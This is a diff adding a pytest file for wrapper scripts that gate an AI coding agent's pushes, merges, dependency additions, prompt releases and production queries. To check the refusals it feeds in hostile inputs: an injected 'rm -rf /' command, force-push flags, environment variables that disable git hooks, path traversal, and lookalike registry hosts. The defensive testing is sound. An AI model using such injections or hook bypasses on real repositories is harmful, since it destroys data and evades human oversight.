@@ -1,0 +1,981 @@
+"""The wrapper scripts (plan 04 T6, section 07 "Risky actions go through wrapper scripts"): each
+checks its arguments and refuses with the fix, logs who, when and what, and cites the owner's grant
+where it needs one. gh, the package registries, uv, psql and claude are fakes: no network."""
+
+from __future__ import annotations
+
+import json
+import os
+import stat
+import subprocess
+import tomllib
+from collections.abc import Callable
+from datetime import date
+from pathlib import Path
+from typing import Any
+
+import pytest
+
+from guard.tests.helpers import config_data, git, init_repo, log_lines, write_config
+from guard.wrappers import accept_edit, add_dep, agent_session, merge, prod_query, prompt_live, protect, push
+from guard.wrappers._common import Refused
+
+AGENT = "orders-agent"
+OWNER = "orders-owner"
+GRANT = "0007"
+TODAY = date(2026, 12, 14)
+GATES = {"low": "warn", "medium": "block", "high": "ask"}
+GRANT_TEXT = (
+    "# 0007 · Agents may merge green changes\n- Date: 2026-12-14\n"
+    '- The owner\'s words: "merge green orders changes yourself"\n- What changed: merge.py allowed\n'
+)
+EMPTY_GRANT = "# 0008 · Draft\n- Date: 2026-12-14\n- The owner's words: \n- What changed: \n"
+
+
+@pytest.fixture(autouse=True)
+def clean_env(monkeypatch: pytest.MonkeyPatch) -> None:
+    for name in ("REKHA_AGENT_LOGIN", "GH_TOKEN", "GITHUB_TOKEN", prod_query.URL_ENV):
+        monkeypatch.delenv(name, raising=False)
+
+
+def make_repo(tmp_path: Path, level: str = "high", **config: Any) -> Path:
+    root = init_repo(tmp_path / "repo")
+    dep = {**config_data()["dep"], "gate": GATES[level], **config.pop("dep", {})}
+    write_config(root, config_data(level=level, dep=dep, **config))
+    decisions = root / "docs" / "decisions"
+    decisions.mkdir(parents=True)
+    (decisions / "0007-agents-may-merge.md").write_text(GRANT_TEXT)
+    (decisions / "0008-draft.md").write_text(EMPTY_GRANT)
+    identities = {"owner_github_login": OWNER, "owner_github_id": 1001, "agent_github_login": AGENT}
+    (root / ".rekha").mkdir(exist_ok=True)
+    (root / ".rekha" / "profile.json").write_text(json.dumps({"schema_version": 1, "identities": identities}))
+    return root
+
+
+Answer = tuple[int, str] | tuple[int, str, str] | Callable[[list[str], dict[str, Any]], Any] | BaseException
+
+
+class FakeRun:
+    """subprocess.run for gh, uv, psql and claude: answers by the command's first words and records
+    every call. git runs for real."""
+
+    def __init__(self, answers: dict[tuple[str, ...], Answer] | None = None):
+        self.answers = dict(answers or {})
+        self.calls: list[tuple[list[str], dict[str, Any]]] = []
+
+    def __call__(self, cmd: list[str], **kwargs: Any) -> subprocess.CompletedProcess[str]:
+        cmd = [str(c) for c in cmd]
+        self.calls.append((cmd, kwargs))
+        for prefix in sorted(self.answers, key=len, reverse=True):
+            if tuple(cmd[: len(prefix)]) == prefix:
+                answer = self.answers[prefix]
+                if isinstance(answer, BaseException):
+                    raise answer
+                if callable(answer):
+                    answer = answer(cmd, kwargs)
+                code, out, err = (*answer, "")[:3]
+                return subprocess.CompletedProcess(cmd, int(code), stdout=str(out), stderr=str(err))
+        if cmd[0] == "git":
+            return subprocess.run(cmd, **kwargs)
+        raise AssertionError(f"unexpected command: {cmd}")
+
+    def ran(self, *prefix: str) -> list[list[str]]:
+        return [cmd for cmd, _ in self.calls if tuple(cmd[: len(prefix)]) == prefix]
+
+    def others(self) -> list[list[str]]:
+        """Every call that wasn't git."""
+        return [cmd for cmd, _ in self.calls if cmd[0] != "git"]
+
+
+def wrapper_log(root: Path) -> list[dict[str, Any]]:
+    return log_lines(root, "wrappers.jsonl")
+
+
+# --- every wrapper ---------------------------------------------------------------------------------
+
+REFUSING_RUNS: dict[str, tuple[Callable[..., int], list[str], str]] = {
+    "push": (push.main, ["--branch", "main"], "high"),
+    "merge": (merge.main, ["12", "--decision", "0099"], "high"),
+    "add_dep": (add_dep.main, ["pypi", "not a name!"], "high"),
+    "prompt_live": (prompt_live.main, ["summarise_order", "2", "--decision", "0099"], "high"),
+    "accept_edit": (accept_edit.main, ["tools/decision.py", "--decision", "0099"], "high"),
+    "protect": (protect.main, ["--apply"], "high"),
+    "agent_session": (agent_session.main, [], "high"),
+    "prod_query": (prod_query.main, ["--file", "query.sql", "--decision", "0099"], "medium"),
+}
+
+
+@pytest.mark.parametrize("script", sorted(REFUSING_RUNS))
+def test_every_wrapper_logs_who_when_what(script: str, tmp_path: Path, monkeypatch: pytest.MonkeyPatch):
+    main, argv, level = REFUSING_RUNS[script]
+    root = make_repo(tmp_path, level)
+    fake = FakeRun({("gh", "api", "user"): (0, AGENT + "\n")})
+    kwargs: dict[str, Any] = {"root": root}
+    if script in ("push", "merge", "protect", "agent_session", "prod_query", "add_dep"):
+        kwargs["run"] = fake
+    if script == "add_dep":
+        kwargs["opener"] = Registry()
+    monkeypatch.setenv("REKHA_AGENT_LOGIN", AGENT)
+    with pytest.raises(Refused):
+        main(argv, **kwargs)
+    line = wrapper_log(root)[-1]
+    assert list(line) == ["ts", "script", "who", "args", "decision_id", "result"]
+    assert line["script"] == script
+    assert line["who"] == f"agent:{AGENT}"
+    assert line["ts"].endswith("Z") and line["ts"][:4].isdigit()
+    assert line["args"] == argv
+    assert line["decision_id"] == ("0099" if "--decision" in argv else None)
+    assert line["result"] == "refused"
+    assert fake.others() in ([], [["gh", "api", "user"]])  # nothing acted
+
+
+def test_a_person_is_logged_by_their_account_name(tmp_path: Path):
+    root = make_repo(tmp_path)
+    with pytest.raises(Refused):
+        push.main(["--branch", "main"], root=root)
+    assert wrapper_log(root)[-1]["who"].startswith("user:")
+
+
+@pytest.mark.parametrize(
+    "script,argv,level",
+    [
+        ("merge", ["12"], "high"),
+        ("prompt_live", ["summarise_order", "2"], "high"),
+        ("accept_edit", ["tools/decision.py"], "high"),
+        ("prod_query", ["--file", "query.sql"], "medium"),
+        ("add_dep", ["pypi", "orders-lib"], "high"),
+    ],
+)
+@pytest.mark.parametrize("decision", [None, "0099", "0008", "7", "0007x", "٠٠٠٧"])
+def test_wrappers_needing_a_grant_refuse_without_an_existing_decision(
+    script: str, argv: list[str], level: str, decision: str | None, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+):
+    root = make_repo(tmp_path, level)
+    (root / "query.sql").write_text("SELECT count(*) FROM orders\n")
+    monkeypatch.setenv(prod_query.URL_ENV, "postgres://reader:pw@db.example.org/orders")
+    fake = FakeRun()
+    opened: list[str] = []
+
+    def opener(url: str, body: bytes | None) -> tuple[int, bytes]:
+        opened.append(url)
+        return 500, b""
+
+    mains: dict[str, Callable[..., int]] = {
+        "merge": lambda a: merge.main(a, root=root, run=fake),
+        "prompt_live": lambda a: prompt_live.main(a, root=root),
+        "accept_edit": lambda a: accept_edit.main(a, root=root),
+        "prod_query": lambda a: prod_query.main(a, root=root, run=fake),
+        "add_dep": lambda a: add_dep.main(a, root=root, run=fake, opener=opener),
+    }
+    args = argv + ([] if decision is None else ["--decision", decision])
+    with pytest.raises(Refused) as refused:
+        mains[script](args)
+    message = str(refused.value.code)
+    assert "decision" in message
+    assert "Fix:" in message
+    assert fake.others() == [] and opened == []  # it refused before acting or asking anyone
+
+
+def test_a_grant_counts_only_from_a_plain_file_in_the_decisions_folder(tmp_path: Path):
+    root = make_repo(tmp_path)
+    decisions = root / "docs" / "decisions"
+    (tmp_path / "elsewhere.md").write_text(GRANT_TEXT.replace("0007", "0009"))
+    (decisions / "0009-linked.md").symlink_to(tmp_path / "elsewhere.md")
+    (decisions / "0010-a.md").write_text(GRANT_TEXT.replace("0007", "0010"))
+    (decisions / "0010-b.md").write_text(GRANT_TEXT.replace("0007", "0010"))
+    for grant in ("0009", "0010"):
+        with pytest.raises(Refused):
+            prompt_live.main(["summarise_order", "2", "--decision", grant], root=root)
+
+
+# --- push ------------------------------------------------------------------------------------------
+
+
+def pushed_repo(tmp_path: Path) -> tuple[Path, Path]:
+    root = make_repo(tmp_path)
+    origin = tmp_path / "origin.git"
+    subprocess.run(["git", "init", "-q", "--bare", "-b", "main", str(origin)], check=True)
+    git(root, "remote", "add", "origin", str(origin))
+    git(root, "push", "-q", "origin", "main")
+    return root, origin
+
+
+def test_push_refuses_main_and_force(tmp_path: Path):
+    root, origin = pushed_repo(tmp_path)
+    main_before = git(origin, "rev-parse", "refs/heads/main")
+    for argv in ([], ["--branch", "main"], ["--branch", "MAIN"]):
+        with pytest.raises(Refused, match="main"):
+            push.main(argv, root=root)
+    git(root, "switch", "-q", "-c", "task-1")
+    (root / "orders.py").write_text("TOTAL = 1\n")
+    git(root, "add", "orders.py")
+    git(root, "commit", "-q", "-m", "orders")
+    for argv in (
+        ["--force"],
+        ["-f"],
+        ["--branch", "task-1", "--force-with-lease"],
+        ["--force-if-includes"],
+        ["--branch", "+task-1"],
+        ["--branch", "task-1:main"],
+        ["--branch", "-d"],
+        ["--mirror"],
+        ["--branch", "task-1", "--delete"],
+    ):
+        with pytest.raises(Refused):
+            push.main(argv, root=root)
+    assert git(origin, "branch", "--list", "task-1") == ""
+
+    assert push.main([], root=root) == 0
+    assert git(origin, "rev-parse", "refs/heads/task-1") == git(root, "rev-parse", "HEAD")
+    assert git(origin, "rev-parse", "refs/heads/main") == main_before
+    assert wrapper_log(root)[-1]["result"] == "pushed"
+
+    pushed = git(root, "rev-parse", "HEAD")
+    git(root, "commit", "-q", "--amend", "-m", "orders, rewritten")  # history rewritten: needs a force
+    with pytest.raises(Refused, match="git push failed"):
+        push.main(["--branch", "task-1"], root=root)
+    assert git(origin, "rev-parse", "refs/heads/task-1") == pushed
+    assert git(origin, "rev-parse", "refs/heads/main") == main_before
+
+
+@pytest.mark.parametrize(
+    "extra",
+    [
+        {"SKIP": "verify"},
+        {"HUSKY": "0"},
+        {"LEFTHOOK": "0"},
+        {"GIT_CONFIG_PARAMETERS": "'core.hooksPath'='/dev/null'"},
+        {"GIT_CONFIG_COUNT": "1", "GIT_CONFIG_KEY_0": "core.hooksPath", "GIT_CONFIG_VALUE_0": "/dev/null"},
+    ],
+)
+def test_push_refuses_an_environment_that_skips_the_checks(extra: dict[str, str], tmp_path: Path):
+    root, origin = pushed_repo(tmp_path)
+    git(root, "switch", "-q", "-c", "task-1")
+    with pytest.raises(Refused, match="checks"):
+        push.main([], root=root, env={**os.environ, **extra})
+    assert git(origin, "branch", "--list", "task-1") == ""
+
+
+def test_push_refuses_a_detached_head_and_a_missing_branch(tmp_path: Path):
+    root, _ = pushed_repo(tmp_path)
+    with pytest.raises(Refused, match="no-such-branch"):
+        push.main(["--branch", "no-such-branch"], root=root)
+    git(root, "switch", "-q", "--detach")
+    with pytest.raises(Refused, match="branch"):
+        push.main([], root=root)
+
+
+# --- merge -----------------------------------------------------------------------------------------
+
+HEAD_SHA = "a" * 40
+
+
+def merge_fake(checks: list[dict[str, str]], **view: Any) -> FakeRun:
+    pr = {"state": "OPEN", "isDraft": False, "headRefOid": HEAD_SHA, "mergeable": "MERGEABLE", **view}
+    return FakeRun(
+        {
+            ("gh", "pr", "view"): (0, json.dumps(pr)),
+            ("gh", "pr", "checks"): (0, json.dumps(checks)),
+            ("gh", "pr", "merge"): (0, ""),
+        }
+    )
+
+
+def test_merge_needs_green_checks_and_merges_only_the_checked_commit(tmp_path: Path):
+    root = make_repo(tmp_path)
+    green = [{"name": "verify", "bucket": "pass"}, {"name": "audit", "bucket": "skipping"}]
+    for checks, view in (
+        ([{"name": "verify", "bucket": "fail"}], {}),
+        ([{"name": "verify", "bucket": "pending"}], {}),
+        ([{"name": "lint", "bucket": "pass"}], {}),  # the required check never ran
+        ([{"name": "verify", "bucket": "pass"}, {"name": "e2e", "bucket": "fail"}], {}),
+        ([], {}),
+        (green, {"isDraft": True}),
+        (green, {"state": "MERGED"}),
+        (green, {"mergeable": "CONFLICTING"}),
+    ):
+        fake = merge_fake(checks, **view)
+        with pytest.raises(Refused):
+            merge.main(["12", "--decision", GRANT], root=root, run=fake)
+        assert fake.ran("gh", "pr", "merge") == []
+    for bad in ("12; rm -rf /", "-1", "0", "https://github.com/o/r/pull/12"):
+        fake = merge_fake(green)
+        with pytest.raises(Refused):
+            merge.main([bad, "--decision", GRANT], root=root, run=fake)
+        assert fake.others() == []
+
+    fake = merge_fake(green)
+    assert merge.main(["12", "--decision", GRANT], root=root, run=fake) == 0
+    assert fake.ran("gh", "pr", "merge") == [["gh", "pr", "merge", "12", "--merge", "--match-head-commit", HEAD_SHA]]
+    assert wrapper_log(root)[-1] | {"ts": ""} == {
+        "ts": "",
+        "script": "merge",
+        "who": wrapper_log(root)[-1]["who"],
+        "args": ["12", "--decision", GRANT],
+        "decision_id": GRANT,
+        "result": "merged",
+    }
+
+
+# --- add_dep ---------------------------------------------------------------------------------------
+
+
+class Registry:
+    """The registries and OSV, as an opener(url, body) -> (status, bytes)."""
+
+    def __init__(self, *, doubtful: bool = False, known: bool = True):
+        first = "2026-12-04T10:00:00Z" if doubtful else "2019-03-02T10:00:00Z"
+        downloads = 20 if doubtful else 250_000
+        self.urls: list[str] = []
+        self.routes: dict[str, tuple[int, Any]] = {
+            "https://pypi.org/pypi/orders-lib/json": (
+                200,
+                {
+                    "info": {"name": "orders-lib", "version": "2.1.0"},
+                    "releases": {
+                        "1.0.0": [{"upload_time_iso_8601": first}],
+                        "2.1.0": [{"upload_time_iso_8601": first}],
+                    },
+                },
+            ),
+            "https://pypistats.org/api/packages/orders-lib/recent": (200, {"data": {"last_month": downloads}}),
+            "https://registry.npmjs.org/@orders%2fwidgets": (
+                200,
+                {"dist-tags": {"latest": "3.0.1"}, "time": {"created": first, "3.0.1": first}},
+            ),
+            "https://api.npmjs.org/downloads/point/last-month/@orders/widgets": (200, {"downloads": downloads}),
+            "https://api.osv.dev/v1/query": (200, {}),
+        }
+        if not known:
+            self.routes = {url: (404, {"message": "Not Found"}) for url in self.routes if "osv" not in url}
+
+    def __call__(self, url: str, body: bytes | None) -> tuple[int, bytes]:
+        self.urls.append(url)
+        status, data = self.routes.get(url, (404, {}))
+        if url.endswith("/v1/query"):
+            assert body is not None and json.loads(body)["version"] in ("2.1.0", "3.0.1")
+        return status, json.dumps(data).encode()
+
+
+@pytest.fixture
+def fake_registry() -> Callable[..., Registry]:
+    return Registry
+
+
+def add_fake() -> FakeRun:
+    return FakeRun({("uv",): (0, ""), ("pnpm",): (0, "")})
+
+
+@pytest.mark.parametrize(
+    "level,doubtful,expect", [("low", True, "warn"), ("medium", True, "refuse"), ("high", False, "needs-decision")]
+)
+def test_add_dep_by_level(
+    level: str, doubtful: bool, expect: str, fake_registry: Callable[..., Registry], tmp_path: Path, capsys: Any
+):
+    root = make_repo(tmp_path, level)
+    registry, fake = fake_registry(doubtful=doubtful), add_fake()
+    argv = ["pypi", "orders-lib"]
+    if expect == "warn":
+        assert add_dep.main(argv, root=root, run=fake, opener=registry, today=TODAY) == 0
+        assert fake.ran("uv") == [["uv", "add", "--directory", "backend", "orders-lib==2.1.0"]]
+        err = capsys.readouterr().err
+        assert "doubtful" in err.lower() and "10 days" in err and "20 downloads" in err
+        assert wrapper_log(root)[-1]["result"] == "added-with-warning"
+        return
+    with pytest.raises(Refused) as refused:
+        add_dep.main(argv, root=root, run=fake, opener=registry, today=TODAY)
+    assert fake.others() == []
+    message = str(refused.value.code)
+    if expect == "refuse":
+        assert "10 days" in message and "20 downloads" in message
+        # With the owner's grant, Medium adds it.
+        assert add_dep.main([*argv, "--decision", GRANT], root=root, run=fake, opener=registry, today=TODAY) == 0
+    else:
+        assert "--decision" in message and registry.urls == []  # asked before any lookup
+        assert add_dep.main([*argv, "--decision", GRANT], root=root, run=fake, opener=registry, today=TODAY) == 0
+        assert wrapper_log(root)[-1]["decision_id"] == GRANT
+    assert fake.ran("uv") == [["uv", "add", "--directory", "backend", "orders-lib==2.1.0"]]
+
+
+def test_add_dep_adds_a_good_npm_package_at_its_exact_version(fake_registry: Callable[..., Registry], tmp_path: Path):
+    root = make_repo(tmp_path, "medium")
+    fake = add_fake()
+    assert add_dep.main(["npm", "@orders/widgets"], root=root, run=fake, opener=fake_registry(), today=TODAY) == 0
+    assert fake.ran("pnpm") == [["pnpm", "--dir", "frontend", "add", "--save-exact", "@orders/widgets@3.0.1"]]
+    assert wrapper_log(root)[-1]["result"] == "added"
+
+
+@pytest.mark.parametrize("level", ["low", "medium", "high"])
+@pytest.mark.parametrize("eco,name", [("pypi", "orders-lib"), ("npm", "@orders/widgets")])
+def test_add_dep_unknown_name_is_refused_at_every_level(
+    level: str, eco: str, name: str, fake_registry: Callable[..., Registry], tmp_path: Path
+):
+    root = make_repo(tmp_path, level)
+    fake = add_fake()
+    with pytest.raises(Refused, match="no package"):  # even with the owner's grant
+        add_dep.main([eco, name, "--decision", GRANT], root=root, run=fake, opener=fake_registry(known=False))
+    assert fake.others() == []
+
+
+@pytest.mark.parametrize("name", ["orders lib", "orders-lib==1.0", "-e", "../orders", "git+https://x/y", "a" * 300, ""])
+def test_add_dep_refuses_anything_but_a_plain_name(name: str, fake_registry: Callable[..., Registry], tmp_path: Path):
+    root = make_repo(tmp_path, "low")
+    registry, fake = fake_registry(), add_fake()
+    with pytest.raises(Refused):
+        add_dep.main(["pypi", name], root=root, run=fake, opener=registry, today=TODAY)
+    with pytest.raises(Refused):
+        add_dep.main(["cargo", "orders-lib"], root=root, run=fake, opener=registry, today=TODAY)
+    assert registry.urls == [] and fake.others() == []
+
+
+def test_add_dep_contacts_only_listed_hosts(fake_registry: Callable[..., Registry], tmp_path: Path):
+    root = make_repo(tmp_path, "medium", dep={"hosts": ["pypi.org", "api.osv.dev"]})
+    registry, fake = fake_registry(), add_fake()
+    with pytest.raises(Refused, match="pypistats.org"):  # downloads can't be checked: doubtful
+        add_dep.main(["pypi", "orders-lib"], root=root, run=fake, opener=registry, today=TODAY)
+    assert {url.split("/")[2] for url in registry.urls} == {"pypi.org", "api.osv.dev"}
+    assert fake.others() == []
+
+    full = make_repo(tmp_path / "full", "low")
+    registry = fake_registry()
+    for eco, name in (("pypi", "orders-lib"), ("npm", "@orders/widgets")):
+        add_dep.main([eco, name], root=full, run=add_fake(), opener=registry, today=TODAY)
+    hosts = load_hosts(full)
+    assert registry.urls and all(url.startswith("https://") and url.split("/")[2] in hosts for url in registry.urls)
+
+    for url in ("http://pypi.org/pypi/x/json", "https://evil.example/pypi/x/json", "https://pypi.org.evil.example/x"):
+        with pytest.raises(add_dep.NotAllowed):
+            add_dep.check_url(url, ("pypi.org",))
+    add_dep.check_url("https://pypi.org/pypi/x/json", ("pypi.org",))
+
+
+def load_hosts(root: Path) -> list[str]:
+    return tomllib.loads((root / "tools/guard/config.toml").read_text())["dep"]["hosts"]
+
+
+def test_add_dep_refuses_when_the_registry_cant_be_reached(tmp_path: Path):
+    root = make_repo(tmp_path, "low")
+
+    def down(url: str, body: bytes | None) -> tuple[int, bytes]:
+        raise OSError("network is unreachable")
+
+    fake = add_fake()
+    with pytest.raises(Refused, match="pypi.org"):
+        add_dep.main(["pypi", "orders-lib"], root=root, run=fake, opener=down, today=TODAY)
+    assert fake.others() == []
+
+
+# --- prompt_live -----------------------------------------------------------------------------------
+
+AI = Path("backend/modules/ai")
+LIVE_HEADER = "# Which version of each AI job is live: `<job> = <version>`.\n"
+
+
+def ai_repo(tmp_path: Path) -> Path:
+    root = make_repo(tmp_path)
+    ai = root / AI
+    (ai / "prompts" / "summarise_order").mkdir(parents=True)
+    (ai / "prompts" / "summarise_order" / "v2.md").write_text("# summarise_order, version 2\n")
+    (ai / "evals" / "summarise_order").mkdir(parents=True)
+    (ai / "live.toml").write_text(LIVE_HEADER + "[jobs]\nsummarise_order = 1\nlabel_refund = 3\n")
+    return root
+
+
+def record(**changes: Any) -> dict[str, Any]:
+    data: dict[str, Any] = {
+        "job": "summarise_order",
+        "version": 2,
+        "settings": {"model": "model-large-2", "temperature": 0.2, "tools": []},
+        "runs_per_case": 3,
+        "cases": 12,
+        "passed": 12,
+        "safety_failed": 0,
+        "kind": "auto",
+        "evidence": "docs/research/2026-12-14-summarise-order-v2",
+    }
+    data.update(changes)
+    return data
+
+
+def test_prompt_live_needs_a_passing_record_at_live_settings(tmp_path: Path):
+    root = ai_repo(tmp_path)
+    live = root / AI / "live.toml"
+    path = root / AI / "evals" / "summarise_order" / "v2.json"
+    argv = ["summarise_order", "2", "--decision", GRANT]
+    before = live.read_text()
+
+    with pytest.raises(Refused, match="record"):
+        prompt_live.main(argv, root=root)
+    for bad in (
+        record(safety_failed=1),
+        record(passed=11),
+        record(runs_per_case=1),
+        record(settings={"model": "model-large-2", "tools": []}),
+        record(settings={"model": "", "temperature": 0.2, "tools": []}),
+        record(settings={"model": "model-large-2", "temperature": True, "tools": []}),
+        record(settings="live"),
+        record(version=1),
+        record(job="label_refund"),
+        record(cases=0, passed=0),
+        record(kind="manual"),  # its evidence folder doesn't exist
+        record(kind="guess"),
+        record(passed="12"),
+    ):
+        path.write_text(json.dumps(bad))
+        with pytest.raises(Refused):
+            prompt_live.main(argv, root=root)
+        assert live.read_text() == before
+    path.write_text("{not json")
+    with pytest.raises(Refused):
+        prompt_live.main(argv, root=root)
+    path.write_text(json.dumps(record()))
+    with pytest.raises(Refused, match="v3"):
+        prompt_live.main(["summarise_order", "3", "--decision", GRANT], root=root)  # no prompt file
+    for job in ("Summarise", "../x", "summarise-order"):
+        with pytest.raises(Refused):
+            prompt_live.main([job, "2", "--decision", GRANT], root=root)
+
+    assert prompt_live.main(argv, root=root) == 0
+    data = tomllib.loads(live.read_text())
+    assert data["jobs"] == {"summarise_order": 2, "label_refund": 3}
+    assert data["settings"]["summarise_order"] == {"model": "model-large-2", "temperature": 0.2, "tools": []}
+    assert live.read_text().startswith(LIVE_HEADER)
+    assert wrapper_log(root)[-1]["result"] == "live"
+
+    (root / "docs/research/manual-check").mkdir(parents=True)
+    path.write_text(json.dumps(record(kind="manual", evidence="docs/research/manual-check")))
+    assert prompt_live.main(argv, root=root) == 0
+
+
+# --- accept_edit -----------------------------------------------------------------------------------
+
+
+def sha(data: bytes) -> str:
+    import hashlib
+
+    return hashlib.sha256(data).hexdigest()
+
+
+def manifest_repo(tmp_path: Path) -> Path:
+    root = make_repo(tmp_path)
+    files = {
+        "tools/decision.py": ("owned", b"print('decisions')\n", "755"),
+        "docs/rules.md": ("seeded", b"# Rules\n", "644"),
+        "tools/vendored.py": ("vendored", b"# vendored\n", "644"),
+    }
+    entries: dict[str, Any] = {}
+    for rel, (kind, data, mode) in files.items():
+        path = root / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_bytes(data)
+        path.chmod(int(mode, 8))
+        entries[rel] = {"kind": kind, "sha256": sha(data), "mode": mode}
+        if kind == "vendored":
+            entries[rel] |= {"source": "https://example.org/x", "commit": "abc123", "license": "MIT"}
+    (root / ".rekha" / "manifest.json").write_text(json.dumps({"schema_version": 1, "files": entries}, indent=2))
+    return root
+
+
+def test_accept_edit_updates_hash_and_decision_only_for_owned_files(tmp_path: Path):
+    root = manifest_repo(tmp_path)
+    manifest = root / ".rekha" / "manifest.json"
+    before = json.loads(manifest.read_text())
+
+    with pytest.raises(Refused, match="unchanged"):
+        accept_edit.main(["tools/decision.py", "--decision", GRANT], root=root)
+    for rel in (
+        "docs/rules.md",
+        "tools/vendored.py",
+        "README.md",
+        "../outside.py",
+        "/etc/hosts",
+        ".rekha/manifest.json",
+    ):
+        (root / "docs/rules.md").write_text("# Rules, edited\n")
+        with pytest.raises(Refused):
+            accept_edit.main([rel, "--decision", GRANT], root=root)
+    assert json.loads(manifest.read_text()) == before
+
+    edited = b"print('decisions, edited')\n"
+    (root / "tools/decision.py").write_bytes(edited)
+    (root / "tools/decision.py").chmod(0o644)
+    assert accept_edit.main(["tools/decision.py", "--decision", GRANT], root=root) == 0
+    after = json.loads(manifest.read_text())
+    assert after["files"]["tools/decision.py"] == {
+        "kind": "owned",
+        "sha256": sha(edited),
+        "mode": "644",
+        "decision": GRANT,
+    }
+    assert {k: v for k, v in after["files"].items() if k != "tools/decision.py"} == {
+        k: v for k, v in before["files"].items() if k != "tools/decision.py"
+    }
+    assert manifest.read_text().endswith("}\n") and '  "files": {' in manifest.read_text()
+    assert wrapper_log(root)[-1]["result"] == "accepted"
+
+
+def test_accept_edit_refuses_a_link_and_a_broken_manifest(tmp_path: Path):
+    root = manifest_repo(tmp_path)
+    target = root / "tools/decision.py"
+    target.unlink()
+    target.symlink_to(root / "docs/rules.md")
+    with pytest.raises(Refused):
+        accept_edit.main(["tools/decision.py", "--decision", GRANT], root=root)
+    (root / ".rekha" / "manifest.json").write_text("{")
+    with pytest.raises(Refused, match="manifest"):
+        accept_edit.main(["tools/decision.py", "--decision", GRANT], root=root)
+
+
+# --- protect ---------------------------------------------------------------------------------------
+
+UPGRADE = json.dumps(
+    {
+        "message": "Upgrade to GitHub Pro or make this repository public to enable this feature.",
+        "status": "403",
+    }
+)
+CLASSIC_ON = {
+    "required_status_checks": {"strict": False, "contexts": ["verify"], "checks": [{"context": "verify"}]},
+    "required_pull_request_reviews": {"required_approving_review_count": 1},
+    "allow_force_pushes": {"enabled": False},
+}
+RULES_UPDATE = [{"type": "update", "ruleset_id": 7}, {"type": "pull_request", "ruleset_id": 7}]
+RULESET_7 = {
+    "id": 7,
+    "enforcement": "active",
+    "rules": [{"type": "update"}],
+    "bypass_actors": [{"actor_id": 5, "actor_type": "RepositoryRole"}],
+}
+
+
+def http(status: int, body: Any, reason: str = "") -> tuple[int, str, str]:
+    text = body if isinstance(body, str) else json.dumps(body)
+    out = f"HTTP/2.0 {status} {reason or 'Status'}\r\nContent-Type: application/json\r\n\r\n{text}"
+    return (0 if status < 400 else 1, out, "" if status < 400 else f"gh: request failed (HTTP {status})")
+
+
+def protect_fake(protection: Any, rules: Any, ruleset: Any = None, user: str = OWNER) -> FakeRun:
+    return FakeRun(
+        {
+            ("gh", "api", "--include", "repos/{owner}/{repo}/branches/main/protection"): protection,
+            ("gh", "api", "--include", "repos/{owner}/{repo}/rules/branches/main"): rules,
+            ("gh", "api", "--include", "repos/{owner}/{repo}/rulesets/7"): ruleset or http(200, RULESET_7),
+            ("gh", "api", "user"): (0, user + "\n"),
+            ("gh", "api", "--include", "repos/{owner}/{repo}/rulesets"): http(200, []),
+            ("gh", "api", "--method"): (0, "{}"),
+        }
+    )
+
+
+def github_repo(tmp_path: Path, **config: Any) -> Path:
+    root = make_repo(tmp_path, **config)
+    git(root, "remote", "add", "origin", "https://github.com/orders-org/orders.git")
+    return root
+
+
+def check_json(root: Path, fake: FakeRun, capsys: Any) -> dict[str, Any]:
+    assert protect.main(["--check", "--json"], root=root, run=fake) == 0
+    return json.loads(capsys.readouterr().out)
+
+
+def test_protect_check_maps_403_upgrade_to_not_available_on_plan(tmp_path: Path, capsys: Any):
+    root = github_repo(tmp_path)
+    items = ["pr-required", "verify-required", "no-force-push", "review-by-other", "owner-only-updates"]
+
+    report = check_json(root, protect_fake(http(403, UPGRADE), http(403, UPGRADE)), capsys)
+    assert report["github"] is True and report["branch"] == "main"
+    assert report["items"] == dict.fromkeys(items, "not-available-on-plan")
+
+    stderr_only = (1, "", "gh: Upgrade to GitHub Pro or make this repository public to enable this feature. (HTTP 403)")
+    report = check_json(root, protect_fake(stderr_only, stderr_only), capsys)
+    assert set(report["items"].values()) == {"not-available-on-plan"}
+
+    report = check_json(root, protect_fake(http(404, {"message": "Branch not protected"}), http(200, [])), capsys)
+    assert set(report["items"].values()) == {"off"}
+
+    report = check_json(root, protect_fake(http(200, CLASSIC_ON), http(200, RULES_UPDATE)), capsys)
+    assert set(report["items"].values()) == {"on"}
+
+    anyone = http(200, {**RULESET_7, "bypass_actors": [{"actor_id": 2, "actor_type": "RepositoryRole"}]})
+    report = check_json(root, protect_fake(http(200, CLASSIC_ON), http(200, RULES_UPDATE), anyone), capsys)
+    assert report["items"]["owner-only-updates"] == "off"
+
+    forbidden = http(403, {"message": "Must have admin rights to Repository."})
+    report = check_json(root, protect_fake(forbidden, forbidden), capsys)
+    assert set(report["items"].values()) == {"unknown"}
+
+    missing_gh = FakeRun({("gh",): FileNotFoundError("gh")})
+    report = check_json(root, missing_gh, capsys)
+    assert set(report["items"].values()) == {"unknown"}
+
+    no_merge_rule = github_repo(tmp_path / "solo", rules=[r for r in config_data()["rules"] if r != "R-MERGE"])
+    report = check_json(no_merge_rule, protect_fake(http(200, CLASSIC_ON), http(200, [])), capsys)
+    assert set(report["items"]) == {"pr-required", "verify-required", "no-force-push"}
+
+    plain = make_repo(tmp_path / "plain")
+    report = check_json(plain, FakeRun(), capsys)
+    assert report["github"] is False and set(report["items"].values()) == {"unknown"}
+
+    assert protect.main(["--check"], root=root, run=protect_fake(http(403, UPGRADE), http(403, UPGRADE))) == 0
+    assert "not-available-on-plan" in capsys.readouterr().out
+
+
+def test_protect_apply_refuses_as_the_agent_identity(tmp_path: Path, capsys: Any, monkeypatch: pytest.MonkeyPatch):
+    root = github_repo(tmp_path)
+    as_agent = protect_fake(http(200, CLASSIC_ON), http(200, []), user=AGENT)
+    with pytest.raises(Refused, match="agent"):
+        protect.main(["--apply"], root=root, run=as_agent)
+    assert as_agent.ran("gh", "api", "--method") == []
+
+    someone_else = protect_fake(http(200, CLASSIC_ON), http(200, []), user="orders-helper")
+    with pytest.raises(Refused, match=OWNER):
+        protect.main(["--apply"], root=root, run=someone_else)
+    assert someone_else.ran("gh", "api", "--method") == []
+
+    monkeypatch.setenv("REKHA_AGENT_LOGIN", AGENT)  # inside make agent, even with the owner's gh login
+    inside = protect_fake(http(200, CLASSIC_ON), http(200, []))
+    with pytest.raises(Refused, match="agent"):
+        protect.main(["--apply"], root=root, run=inside)
+    assert inside.ran("gh", "api", "--method") == []
+    monkeypatch.delenv("REKHA_AGENT_LOGIN")
+
+    owner = protect_fake(http(200, CLASSIC_ON), http(200, []))
+    assert protect.main(["--apply"], root=root, run=owner) == 0
